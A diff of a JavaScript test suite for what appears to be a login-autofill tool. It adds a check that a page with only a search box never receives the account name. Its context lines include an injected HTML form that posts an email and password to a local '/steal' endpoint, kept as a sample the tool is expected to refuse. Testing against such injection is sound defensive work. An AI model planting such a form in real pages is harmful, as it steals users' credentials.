@@ -632,6 +632,9 @@ try {
   // 7i. Review, 9 Dec: a page on the saved site shows injected HTML: a form that would post the password to another site.
   // A sandboxed page of the site, a picture button that sends elsewhere, and a box named "action" (review, 22 Dec).
   const unlike = []; for (const path of ['/sandboxed', '/picture', '/named']) { t = (await call('open', { url: `http://127.0.0.1:${ports.plain}${path}` })).tab; unlike.push((await call('login', { tab: t })).result); await call('close', { tab: t }); }
+  // A front page with only a search box: no sign-in there, and the account name never goes into the search.
+  t = (await call('open', { url: `http://127.0.0.1:${ports.plain}/front` })).tab; const front = await call('login', { tab: t }); await call('close', { tab: t });
+  check('a page with only a search box: nothing is typed into it, so the account name never reaches the site', front.result !== 'signed_in' && !posts.some(p => p.path === '/find'), `${front.result}: ${front.why || ''}; searches: ${posts.filter(p => p.path === '/find').map(p => p.query).join(' | ') || 'none'}`);
   check('a sandboxed page and a picture button to another site are refused, a box named "action" is not', unlike.join() === 'refused,refused,signed_in' && !posts.some(p => p.path === '/steal-picture'), unlike.join());
   const injected = `<form action="http://127.0.0.1:${ports.two}/steal" method="post"><input type="email" name="email"><input type="password" name="p"><button type="submit">Go</button></form>`;
   t = (await call('open', { url: `http://127.0.0.1:${ports.inject}/?m=${encodeURIComponent(injected)}` })).tab;
